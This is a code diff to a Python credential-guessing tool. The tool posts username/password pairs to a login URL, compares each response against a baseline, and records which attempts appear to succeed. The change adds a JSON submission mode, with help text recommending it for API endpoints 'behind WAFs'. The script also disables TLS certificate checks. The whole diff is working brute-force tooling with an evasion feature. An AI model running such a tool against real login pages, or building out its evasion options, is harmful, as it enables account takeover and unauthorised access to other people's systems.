@@ -139,15 +139,25 @@ def _parse_extras(s: str) -> dict:
     return out
 
 
-def _try_pair(url: str, data: dict, timeout: int) -> dict:
+def _try_pair(url: str, data: dict, timeout: int,
+              json_mode: bool = False) -> dict:
     """Submit one credential pair. Returns a classification dict."""
     t0 = time.time()
     try:
-        r = requests.post(
-            url, data=data, timeout=timeout, allow_redirects=False,
-            headers={"User-Agent": _UA, "Accept": "text/html,*/*"},
-            verify=False,
-        )
+        if json_mode:
+            r = requests.post(
+                url, json=data, timeout=timeout, allow_redirects=False,
+                headers={"User-Agent": _UA,
+                         "Accept": "application/json,text/html,*/*",
+                         "Content-Type": "application/json"},
+                verify=False,
+            )
+        else:
+            r = requests.post(
+                url, data=data, timeout=timeout, allow_redirects=False,
+                headers={"User-Agent": _UA, "Accept": "text/html,*/*"},
+                verify=False,
+            )
         elapsed = time.time() - t0
         body = (r.text or "")
         set_cookie = r.headers.get("Set-Cookie", "") or ""
@@ -235,6 +245,10 @@ def main() -> int:
     ap.add_argument("--extra-fields", default="",
                     help="Hidden/required fields to include with every "
                          "attempt as k=v,k2=v2 (e.g. 'login=Log+In,remember=')")
+    ap.add_argument("--content-type", default="form",
+                    choices=["form", "json"],
+                    help="Send credentials as form-encoded (default) or JSON. "
+                         "Use 'json' for API endpoints behind WAFs.")
     args = ap.parse_args()
 
     url = args.url.strip()
@@ -255,6 +269,7 @@ def main() -> int:
     _uf = args.username_field.strip()
     user_field = "" if _uf == "__PASSWORD_ONLY__" else _uf
     pw_field = args.password_field.strip() or "password"
+    json_mode = args.content_type == "json"
 
     try:
         requests.packages.urllib3.disable_warnings()  # type: ignore[attr-defined]
@@ -275,7 +290,7 @@ def main() -> int:
     if user_field:
         _base_data[user_field] = _base_user
     _base_data[pw_field] = _base_pw
-    baseline = _try_pair(url, _base_data, _REQ_TIMEOUT)
+    baseline = _try_pair(url, _base_data, _REQ_TIMEOUT, json_mode=json_mode)
     trace.append({"phase": "baseline", "user": _base_user,
                   "status": baseline["status"],
                   "set_cookie": baseline.get("set_cookie", "")[:120],
@@ -297,7 +312,7 @@ def main() -> int:
         if user_field:
             data[user_field] = u
         data[pw_field] = pw
-        att = _try_pair(url, data, _REQ_TIMEOUT)
+        att = _try_pair(url, data, _REQ_TIMEOUT, json_mode=json_mode)
         succ, reason = _looks_like_login_success(baseline, att)
         row = {"user": u, "pass": pw, "status": att["status"],
                "set_cookie": att.get("set_cookie", "")[:120],
